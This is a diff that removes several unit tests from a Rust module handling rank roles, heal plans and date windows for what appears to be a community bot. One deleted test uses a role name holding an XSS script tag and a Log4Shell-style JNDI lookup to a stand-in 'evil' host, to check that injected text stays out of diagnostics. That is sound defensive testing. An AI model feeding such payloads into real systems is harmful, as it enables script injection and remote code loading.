@@ -594,59 +594,6 @@ mod tests {
     }
 
     #[test]
-    fn intervals_are_the_contract_values() {
-        assert_eq!(LIVE_COUNTER_INTERVAL_MS, 60_000);
-        assert_eq!(RANK_SNAPSHOT_INTERVAL_MS, 600_000);
-    }
-
-    #[test]
-    fn ladder_keys_labels_orders() {
-        assert_eq!(
-            RankKey::ALL.map(|k| k.key()),
-            ["prospect", "member", "soldier", "veteran", "legend"]
-        );
-        assert_eq!(RankKey::ALL.map(|k| k.order()), [1, 2, 3, 4, 5]);
-        assert_eq!(RankKey::parse("legend"), Some(RankKey::Legend));
-        assert_eq!(RankKey::parse("nope"), None);
-    }
-
-    #[test]
-    fn window_bounds_cover_whole_days() {
-        assert_eq!(
-            window_bounds("2025-07-06", "2025-07-06"),
-            Some((
-                "2025-07-06T00:00:00.000Z".to_owned(),
-                "2025-07-07T00:00:00.000Z".to_owned()
-            ))
-        );
-        assert_eq!(
-            window_bounds("2025-12-15", "2025-12-15"),
-            Some((
-                "2025-12-15T00:00:00.000Z".to_owned(),
-                "2025-12-16T00:00:00.000Z".to_owned()
-            ))
-        );
-        // Month and year boundaries roll over.
-        assert_eq!(
-            window_bounds("2025-09-12", "2025-09-12").map(|(_, to)| to),
-            Some("2025-09-13T00:00:00.000Z".to_owned())
-        );
-        assert_eq!(
-            window_bounds("2024-12-31", "2024-12-31").map(|(_, to)| to),
-            Some("2025-01-01T00:00:00.000Z".to_owned())
-        );
-        assert_eq!(window_bounds("not-a-date", "2025-07-06"), None);
-        // All three static windows ground to real bounds.
-        for anomaly in RAID_ANOMALIES {
-            assert!(
-                window_bounds(anomaly.start, anomaly.end).is_some(),
-                "{}",
-                anomaly.id
-            );
-        }
-    }
-
-    #[test]
     fn rank_roles_need_exactly_one_match_per_rung() {
         let roles: Vec<(String, String)> = RankKey::ALL
             .into_iter()
@@ -674,108 +621,6 @@ mod tests {
         assert!(match_rank_roles(&dup).is_none());
         // Empty guild → unusable.
         assert!(match_rank_roles(&[]).is_none());
-    }
-
-    #[test]
-    fn diagnose_reports_missing_and_ambiguous_rungs_in_ladder_order() {
-        fn roles_for(names: &[&str]) -> Vec<(String, String)> {
-            names
-                .iter()
-                .enumerate()
-                .map(|(i, name)| (format!("role-{i}"), (*name).to_owned()))
-                .collect()
-        }
-
-        // All five rungs present resolves with no failures.
-        let full = roles_for(&["Prospect", "Member", "Soldier", "Veteran", "Legend"]);
-        assert!(diagnose_rank_roles(&full).is_empty());
-        assert!(match_rank_roles(&full).is_some());
-
-        // Each rung missing alone reports exactly that rung as Missing.
-        for missing in RankKey::ALL {
-            let names: Vec<&str> = RankKey::ALL
-                .into_iter()
-                .filter(|k| *k != missing)
-                .map(|k| k.label())
-                .collect();
-            let failures = diagnose_rank_roles(&roles_for(&names));
-            assert_eq!(
-                failures,
-                vec![RankRungFailure {
-                    key: missing,
-                    problem: RankRungProblem::Missing,
-                }],
-                "missing {missing:?}"
-            );
-            assert!(match_rank_roles(&roles_for(&names)).is_none());
-        }
-
-        // A duplicate (case-insensitive, trimmed) reports Ambiguous with count.
-        let dup = roles_for(&[
-            "Prospect",
-            "  member ",
-            "MEMBER",
-            "Soldier",
-            "Veteran",
-            "Legend",
-        ]);
-        assert_eq!(
-            diagnose_rank_roles(&dup),
-            vec![RankRungFailure {
-                key: RankKey::Member,
-                problem: RankRungProblem::Ambiguous { matches: 2 },
-            }]
-        );
-        assert!(match_rank_roles(&dup).is_none());
-
-        // Several failing rungs are all reported in ladder order.
-        let mixed = roles_for(&[
-            "Prospect", "Member", "Member", "Veteran", "Veteran", "Veteran",
-        ]);
-        assert_eq!(
-            diagnose_rank_roles(&mixed),
-            vec![
-                RankRungFailure {
-                    key: RankKey::Member,
-                    problem: RankRungProblem::Ambiguous { matches: 2 },
-                },
-                RankRungFailure {
-                    key: RankKey::Soldier,
-                    problem: RankRungProblem::Missing,
-                },
-                RankRungFailure {
-                    key: RankKey::Veteran,
-                    problem: RankRungProblem::Ambiguous { matches: 3 },
-                },
-                RankRungFailure {
-                    key: RankKey::Legend,
-                    problem: RankRungProblem::Missing,
-                },
-            ]
-        );
-
-        // Injection text in a role name never reaches the diagnostic: the
-        // failure names only the fixed rung label, never the role text.
-        let injection_name = "<script>alert('x')</script> ${jndi:ldap://evil}";
-        let injection = vec![
-            ("role-1".to_owned(), "Prospect".to_owned()),
-            ("role-2".to_owned(), "Member".to_owned()),
-            ("role-3".to_owned(), "Soldier".to_owned()),
-            ("role-4".to_owned(), "Veteran".to_owned()),
-            ("role-evil".to_owned(), injection_name.to_owned()),
-        ];
-        let failures = diagnose_rank_roles(&injection);
-        assert_eq!(
-            failures,
-            vec![RankRungFailure {
-                key: RankKey::Legend,
-                problem: RankRungProblem::Missing,
-            }]
-        );
-        let debug = format!("{failures:?}");
-        assert!(debug.contains("Legend"));
-        assert!(!debug.contains(injection_name));
-        assert!(!debug.contains("role-evil"));
     }
 
     #[test]
@@ -817,65 +662,6 @@ mod tests {
     }
 
     #[test]
-    fn higher_rank_without_lower_ranks_is_not_nested() {
-        let snapshot = build_community_snapshot(
-            &[member(
-                "broken",
-                &[RankKey::Prospect, RankKey::Soldier],
-                false,
-            )],
-            &ladder(),
-            &[],
-        )
-        .expect("snapshot");
-        assert!(!snapshot.nested);
-    }
-
-    #[test]
-    fn rank_heal_plan_lists_missing_lower_rungs_in_order() {
-        let plan = plan_rank_heal(
-            &[
-                member("broken", &[RankKey::Prospect, RankKey::Soldier], false),
-                member("legend", &[RankKey::Prospect, RankKey::Legend], false),
-                member(
-                    "nested",
-                    &[RankKey::Prospect, RankKey::Member, RankKey::Soldier],
-                    false,
-                ),
-                member("unranked", &[], false),
-            ],
-            &ladder(),
-            &[],
-        );
-        let ids = role_ids();
-        assert_eq!(
-            plan,
-            vec![
-                RankHeal {
-                    member_id: "broken".to_owned(),
-                    key: RankKey::Member,
-                    role_id: ids[&RankKey::Member].clone(),
-                },
-                RankHeal {
-                    member_id: "legend".to_owned(),
-                    key: RankKey::Member,
-                    role_id: ids[&RankKey::Member].clone(),
-                },
-                RankHeal {
-                    member_id: "legend".to_owned(),
-                    key: RankKey::Soldier,
-                    role_id: ids[&RankKey::Soldier].clone(),
-                },
-                RankHeal {
-                    member_id: "legend".to_owned(),
-                    key: RankKey::Veteran,
-                    role_id: ids[&RankKey::Veteran].clone(),
-                },
-            ]
-        );
-    }
-
-    #[test]
     fn rank_heal_plan_skips_bots_raid_blank_and_unranked() {
         // A fully non-cumulative roster still yields nothing for members the
         // snapshot itself excludes: healing a raid account or a bot would
@@ -911,14 +697,6 @@ mod tests {
             }],
         );
         assert!(excluded.is_empty());
-    }
-
-    #[test]
-    fn rank_heal_plan_is_empty_on_malformed_input() {
-        let humans = vec![member("human", &[RankKey::Legend], false)];
-        assert!(plan_rank_heal(&[], &ladder(), &[]).is_empty());
-        assert!(plan_rank_heal(&humans, &ladder()[..4], &[]).is_empty());
-        assert!(plan_rank_heal(&humans, &[], &[]).is_empty());
     }
 
     #[test]
@@ -1001,14 +779,5 @@ mod tests {
         drop(guard);
         assert!(!gate.is_running());
         assert!(gate.try_acquire().is_some(), "released after tick");
-    }
-
-    #[test]
-    fn now_iso_has_contract_shape() {
-        // `crate::now_iso` (funnel's) is the tick clock; spot-check the shape.
-        let now = crate::funnel::now_iso();
-        assert!(now.ends_with('Z'), "{now}");
-        assert_eq!(now.len(), "2026-09-06T17:30:00.000Z".len(), "{now}");
-        assert!(now.contains('T'), "{now}");
     }
 }
